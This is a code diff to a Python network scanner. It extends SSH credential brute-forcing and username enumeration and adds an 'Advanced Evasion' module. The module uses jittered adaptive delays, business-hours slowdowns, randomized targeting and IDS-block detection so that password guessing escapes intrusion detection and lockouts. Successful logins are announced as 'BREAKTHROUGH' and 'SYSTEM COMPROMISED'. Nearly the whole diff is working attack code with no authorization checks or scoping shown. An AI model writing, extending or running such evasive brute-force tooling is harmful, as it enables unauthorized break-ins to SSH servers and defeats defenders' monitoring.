@@ -19,22 +19,32 @@ except ImportError:
 try:
     from config import (
         DEFAULT_PORTS, SSH_CONFIG, NETWORK_CONFIG, SERVICE_PORTS,
-        COMMON_PASSWORDS, COMMON_USERNAMES, VULNERABLE_SSH_VERSIONS
+        COMMON_PASSWORDS, COMMON_USERNAMES, VULNERABLE_SSH_VERSIONS,
+        FTP_CONFIG, HTTP_CONFIG, DB_CONFIG, SMB_CONFIG, TELNET_CONFIG,
+        EVASION_CONFIG
     )
 except ImportError:
     # Fallback configuration if config.py is not available
     DEFAULT_PORTS = {
         'basic': [22, 80, 443, 8080],
-        'common': [22, 80, 443, 8080, 21, 23, 25, 53, 110, 143, 993, 995]
+        'common': [22, 80, 443, 8080, 21, 23, 25, 53, 110, 143, 993, 995],
+        'extended': [21, 22, 23, 25, 53, 80, 110, 143, 443, 993, 995, 8080, 3389, 5432, 3306, 445, 139, 6379, 9200, 27017]
     }
     SSH_CONFIG = {'max_credential_attempts': 50, 'connection_timeout': 3, 'max_workers': 5}
     NETWORK_CONFIG = {'ping_timeout': 1, 'max_ping_workers': 100, 'progress_interval': 50}
     SERVICE_PORTS = {21: "FTP", 22: "SSH", 23: "Telnet", 25: "SMTP", 53: "DNS", 80: "HTTP",
                     110: "POP3", 143: "IMAP", 443: "HTTPS", 993: "IMAPS", 995: "POP3S",
-                    8080: "HTTP-Alt", 3389: "RDP", 5432: "PostgreSQL", 3306: "MySQL"}
+                    8080: "HTTP-Alt", 3389: "RDP", 5432: "PostgreSQL", 3306: "MySQL",
+                    445: "SMB", 139: "NetBIOS", 6379: "Redis", 9200: "Elasticsearch", 27017: "MongoDB"}
     COMMON_PASSWORDS = ['admin', 'password', '123456', 'root', 'pass', 'test']
     COMMON_USERNAMES = ['root', 'admin', 'user', 'test', 'guest']
     VULNERABLE_SSH_VERSIONS = ["7.4", "6.6", "5.3"]
+    FTP_CONFIG = {'timeout': 10}
+    HTTP_CONFIG = {'timeout': 10}
+    DB_CONFIG = {}
+    SMB_CONFIG = {'timeout': 10}
+    TELNET_CONFIG = {'timeout': 10}
+    EVASION_CONFIG = {'enable_adaptive_delays': True, 'max_delay_seconds': 30, 'stealth_mode_default': True}
 
 class NetworkScanner:
     def __init__(self):
@@ -42,6 +52,11 @@ class NetworkScanner:
         # Use configuration values
         self.common_passwords = COMMON_PASSWORDS
         self.common_usernames = COMMON_USERNAMES
+        # Findings accumulator for service checks
+        self.service_findings = {}
+        # Evasion tracking
+        self.host_evasion_data = {}  # Track per-host evasion metrics
+        self.global_delay_multiplier = 1.0
 
     def get_local_ip(self):
         """
@@ -341,43 +356,88 @@ class NetworkScanner:
         except Exception as e:
             return f"Error: {str(e)}"
 
-    def test_ssh_connection(self, host, username, password, port=22, timeout=None):
+    def test_ssh_connection(self, host, username, password, port=22, timeout=None, stealth_mode=True):
         """
-        Test a single SSH connection attempt.
+        Test a single SSH connection attempt with advanced evasion techniques.
         """
         if not SSH_AVAILABLE:
             return False
             
         if timeout is None:
-            timeout = SSH_CONFIG.get('connection_timeout', 3)
+            timeout = SSH_CONFIG.get('connection_timeout', 10)  # Increased timeout
             
         try:
             client = paramiko.SSHClient()
             client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
             
-            client.connect(
-                hostname=host,
-                port=port,
-                username=username,
-                password=password,
-                timeout=timeout,
-                allow_agent=False,
-                look_for_keys=False
-            )
+            # Advanced evasion: Use different connection parameters
+            connect_kwargs = {
+                'hostname': host,
+                'port': port,
+                'username': username,
+                'password': password,
+                'timeout': timeout,
+                'allow_agent': False,
+                'look_for_keys': False,
+                'compress': False,  # Disable compression to avoid detection patterns
+                'banner_timeout': 30,  # Longer banner timeout
+                'auth_timeout': 30,    # Longer auth timeout
+            }
+            
+            if stealth_mode:
+                # Add randomized connection parameters for stealth
+                import random
+                connect_kwargs.update({
+                    'gss_auth': False,
+                    'gss_kex': False,
+                    'disabled_algorithms': {
+                        'kex': ['diffie-hellman-group1-sha1'],  # Avoid weak algorithms
+                    }
+                })
+            
+            client.connect(**connect_kwargs)
             
             # If we get here, authentication succeeded
             client.close()
             return True
             
         except paramiko.AuthenticationException:
+            try:
+                client.close()
+            except:
+                pass
             return False  # Authentication failed (expected)
         except paramiko.SSHException as e:
+            try:
+                client.close()
+            except:
+                pass
             if "Authentication failed" in str(e):
                 return False
+            elif "Invalid packet blocking" in str(e):
+                print(f"🛡️  IDS/IPS detected blocking connections to {host}")
+                return 'blocked'
+            elif "Error reading SSH protocol banner" in str(e):
+                print(f"⚠️  Banner timeout on {host} - target may be rate limiting")
+                return 'timeout'
             else:
                 print(f"SSH Error for {host}: {e}")
                 return False
+        except socket.timeout:
+            try:
+                client.close()
+            except:
+                pass
+            print(f"⏰ Connection timeout to {host} - target may be blocking")
+            return 'timeout'
         except Exception as e:
+            try:
+                client.close()
+            except:
+                pass
+            if "timed out" in str(e).lower():
+                print(f"⏰ Connection timeout to {host} - implementing evasive delay")
+                return 'timeout'
             print(f"Connection error to {host}: {e}")
             return False
 
@@ -1222,8 +1282,12 @@ class NetworkScanner:
         
         def test_user_advanced(username):
             """
-            Test a username using multiple detection methods.
+            Test a username using multiple detection methods with enhanced evasion.
             """
+            # Check if host should be skipped
+            if self.should_skip_host(host):
+                return {'username': username, 'timing_samples': [], 'response_patterns': [], 'connection_behaviors': []}
+                
             results = {
                 'username': username,
                 'timing_samples': [],
@@ -1231,8 +1295,16 @@ class NetworkScanner:
                 'connection_behaviors': []
             }
             
+            # Reduced samples to avoid detection
+            sample_count = 3 if host not in self.host_evasion_data else 2
+            
             # Multiple samples for statistical significance
-            for sample in range(5):
+            for sample in range(sample_count):
+                # Implement stealth delay between samples
+                if sample > 0:
+                    stealth_delay = self.get_adaptive_delay(host)
+                    time.sleep(stealth_delay)
+                
                 start_time = time.time()
                 response_size = 0
                 connection_state = 'unknown'
@@ -1241,30 +1313,52 @@ class NetworkScanner:
                     client = paramiko.SSHClient()
                     client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
                     
+                    # Enhanced connection parameters for evasion
+                    connect_kwargs = {
+                        'hostname': host,
+                        'port': 22,
+                        'username': username,
+                        'password': f"invalid_password_{sample}_{hash(username) % 1000}",  # Randomized passwords
+                        'timeout': 8,  # Longer timeout
+                        'allow_agent': False,
+                        'look_for_keys': False,
+                        'compress': False,
+                        'banner_timeout': 15,
+                        'auth_timeout': 15
+                    }
+                    
                     # Attempt connection with invalid password
                     try:
-                        client.connect(
-                            hostname=host,
-                            port=22,
-                            username=username,
-                            password=f"invalid_password_{sample}",
-                            timeout=2,
-                            allow_agent=False,
-                            look_for_keys=False,
-                            compress=False
-                        )
+                        client.connect(**connect_kwargs)
                         connection_state = 'unexpected_success'
                     except paramiko.AuthenticationException as e:
                         response_size = len(str(e))
                         connection_state = 'auth_failed'
                         results['response_patterns'].append(str(e))
                     except paramiko.SSHException as e:
-                        connection_state = 'ssh_error'
+                        if "Invalid packet blocking" in str(e):
+                            connection_state = 'blocked'
+                            self.update_host_evasion_data(host, 'blocked')
+                        elif "Error reading SSH protocol banner" in str(e):
+                            connection_state = 'timeout'
+                            self.update_host_evasion_data(host, 'timeout')
+                        else:
+                            connection_state = 'ssh_error'
                         results['response_patterns'].append(str(e))
+                    except socket.timeout:
+                        connection_state = 'timeout'
+                        self.update_host_evasion_data(host, 'timeout')
                     except Exception as e:
-                        connection_state = 'connection_error'
+                        if "timed out" in str(e).lower():
+                            connection_state = 'timeout'
+                            self.update_host_evasion_data(host, 'timeout')
+                        else:
+                            connection_state = 'connection_error'
                     
-                    client.close()
+                    try:
+                        client.close()
+                    except:
+                        pass
                     
                 except Exception:
                     connection_state = 'failed_to_connect'
@@ -1275,8 +1369,14 @@ class NetworkScanner:
                 results['timing_samples'].append(timing)
                 results['connection_behaviors'].append(connection_state)
                 
-                # Small randomized delay to avoid detection
-                time.sleep(0.05 + (hash(username) % 100) / 1000.0)
+                # Update evasion data with successful connection
+                if connection_state in ['auth_failed', 'ssh_error']:
+                    self.update_host_evasion_data(host, False)  # Successful connection, failed auth
+                
+                # Break early if we detect blocking
+                if connection_state in ['blocked', 'timeout']:
+                    print(f"\n   ⚠️  {username}: Connection issues detected, adapting...")
+                    break
             
             return results
         
@@ -1484,7 +1584,7 @@ class NetworkScanner:
     
     def smart_password_attack(self, host, usernames):
         """
-        Smart password attack with evasion techniques.
+        Smart password attack with advanced evasion techniques.
         
         Args:
             host (str): Target host
@@ -1493,19 +1593,32 @@ class NetworkScanner:
         Returns:
             bool: True if credentials found
         """
-        print(f"\n🚀 Smart Password Attack on {len(usernames)} users")
+        print(f"\n🚀 Enhanced Smart Password Attack on {len(usernames)} users")
+        print(f"🛡️  Using advanced evasion and IDS bypass techniques")
+        
+        # Check if host should be skipped due to previous blocking
+        if self.should_skip_host(host):
+            return False
         
         # Smart password generation
         smart_passwords = self.generate_smart_passwords(usernames)
         
         print(f"   📋 Generated {len(smart_passwords)} targeted passwords")
-        print(f"   ⏱️  Using evasion techniques to avoid detection")
+        print(f"   ⏱️  Adaptive evasion enabled based on target response")
         
         found_credentials = []
         attempt_count = 0
-        max_attempts_per_user = 8  # Limit to avoid lockouts
+        max_attempts_per_user = 6  # Reduced to avoid lockouts
         
-        for username in usernames:
+        # Randomize username order to avoid patterns
+        randomized_usernames = self.implement_connection_rotation(usernames)
+        
+        for user_index, username in enumerate(randomized_usernames):
+            # Check if we should skip this host due to blocking
+            if self.should_skip_host(host):
+                print(f"\n🛡️  Host {host} appears to be blocking - aborting attack")
+                break
+                
             print(f"\n🎯 Targeting user: {username}")
             
             # Get user-specific passwords first
@@ -1514,28 +1627,39 @@ class NetworkScanner:
             for i, password in enumerate(user_passwords[:max_attempts_per_user], 1):
                 print(f"\r   Attempt {i}/{max_attempts_per_user}: {password:<15}", end="", flush=True)
                 
-                if self.test_ssh_connection(host, username, password):
+                # Implement advanced stealth delay
+                if i > 1:  # No delay for first attempt
+                    self.advanced_stealth_delay(host, attempt_count)
+                
+                # Test connection with enhanced error handling
+                connection_result = self.test_ssh_connection(host, username, password, stealth_mode=True)
+                
+                # Update evasion data based on result
+                self.update_host_evasion_data(host, connection_result)
+                
+                if connection_result is True:
                     found_credentials.append((username, password))
                     print(f"\n   🎉 🚨 BREAKTHROUGH: {username}:{password} 🚨")
                     break
+                elif connection_result in ['blocked', 'timeout']:
+                    print(f"\n   ⚠️  Connection issues detected - adapting strategy...")
+                    # Implement longer delay after issues
+                    time.sleep(5 + (attempt_count * 0.5))
                 
                 attempt_count += 1
                 
-                # Smart delays to avoid detection
-                if attempt_count % 3 == 0:
-                    time.sleep(1)  # Longer pause every 3 attempts
-                else:
-                    time.sleep(0.3)  # Short pause between attempts
-                
-                # Extra pause after failed attempts on same user
-                if i % 4 == 0:
-                    time.sleep(2)
+                # Break if too many consecutive failures
+                if attempt_count > 15 and not found_credentials:
+                    print(f"\n🛡️  Too many consecutive failures - target may have detection")
+                    break
             
             print()  # New line after user attempts
             
-            # Pause between users
-            if username != usernames[-1]:  # Not the last user
-                time.sleep(3)
+            # Implement longer pause between users
+            if username != randomized_usernames[-1]:  # Not the last user
+                inter_user_delay = self.get_adaptive_delay(host) + 2.0
+                print(f"🕰️  Inter-user delay: {inter_user_delay:.1f}s")
+                time.sleep(inter_user_delay)
         
         if found_credentials:
             print(f"\n🚨 🎆 SYSTEM COMPROMISED! 🎆")
@@ -1771,6 +1895,119 @@ class NetworkScanner:
             issues.append(f"SSH configuration test error: {str(e)[:50]}")
         
         return issues
+
+    # =========================
+    # Advanced Evasion Methods
+    # =========================
+    
+    def update_host_evasion_data(self, host, connection_result, response_time=None):
+        """
+        Update evasion data based on connection results.
+        """
+        if host not in self.host_evasion_data:
+            self.host_evasion_data[host] = {
+                'blocked_count': 0,
+                'timeout_count': 0,
+                'success_count': 0,
+                'last_success': None,
+                'adaptive_delay': 1.0,
+                'detection_risk': 'low',
+                'recommended_delay': 2.0
+            }
+        
+        data = self.host_evasion_data[host]
+        
+        if connection_result == 'blocked':
+            data['blocked_count'] += 1
+            data['adaptive_delay'] *= 2.0  # Double delay after block
+            data['detection_risk'] = 'high'
+            data['recommended_delay'] = max(data['recommended_delay'] * 1.5, 10.0)
+        elif connection_result == 'timeout':
+            data['timeout_count'] += 1
+            data['adaptive_delay'] *= 1.5  # Increase delay after timeout
+            data['detection_risk'] = 'medium' if data['detection_risk'] == 'low' else 'high'
+            data['recommended_delay'] = max(data['recommended_delay'] * 1.2, 5.0)
+        elif connection_result in [True, False]:  # Successful connection (auth success/fail)
+            data['success_count'] += 1
+            data['last_success'] = time.time()
+            if data['adaptive_delay'] > 1.0:
+                data['adaptive_delay'] *= 0.8  # Slowly reduce delay on success
+            if data['detection_risk'] == 'high' and data['success_count'] > 3:
+                data['detection_risk'] = 'medium'
+    
+    def get_adaptive_delay(self, host):
+        """
+        Calculate adaptive delay based on host behavior.
+        """
+        import random
+        
+        if host not in self.host_evasion_data:
+            return random.uniform(0.5, 2.0)
+        
+        data = self.host_evasion_data[host]
+        base_delay = data['recommended_delay']
+        
+        # Add jitter to avoid detection patterns
+        jitter = random.uniform(0.5, 1.5)
+        final_delay = base_delay * jitter * self.global_delay_multiplier
+        
+        # Cap delays to reasonable limits
+        return min(final_delay, 30.0)
+    
+    def should_skip_host(self, host, threshold=5):
+        """
+        Determine if a host should be skipped due to excessive blocking.
+        """
+        if host not in self.host_evasion_data:
+            return False
+        
+        data = self.host_evasion_data[host]
+        total_blocks = data['blocked_count'] + data['timeout_count']
+        
+        if total_blocks >= threshold:
+            print(f"🛡️  Skipping {host} - detected active blocking/IDS (failed {total_blocks} times)")
+            return True
+        
+        return False
+    
+    def implement_connection_rotation(self, host_list):
+        """
+        Rotate through hosts to avoid concentration on single target.
+        """
+        import random
+        rotated = host_list.copy()
+        random.shuffle(rotated)  # Randomize order
+        return rotated
+    
+    def advanced_stealth_delay(self, host, attempt_number):
+        """
+        Implement advanced stealth delays with multiple evasion techniques.
+        """
+        import random
+        
+        base_delay = self.get_adaptive_delay(host)
+        
+        # Progressive delays - increase with attempt number
+        progressive_multiplier = 1.0 + (attempt_number * 0.3)
+        
+        # Random variance to break patterns
+        variance = random.uniform(0.7, 1.8)
+        
+        # Time-based delays (slower during business hours)
+        from datetime import datetime
+        current_hour = datetime.now().hour
+        if 8 <= current_hour <= 18:  # Business hours
+            time_multiplier = 1.5
+        else:
+            time_multiplier = 0.8
+        
+        final_delay = base_delay * progressive_multiplier * variance * time_multiplier
+        
+        # Implement the delay
+        print(f"🕰️  Stealth delay: {final_delay:.2f}s (adaptive evasion for {host})")
+        time.sleep(final_delay)
+        
+        return final_delay
     
     def run_ssh_security_tests(self, ssh_hosts):
         """
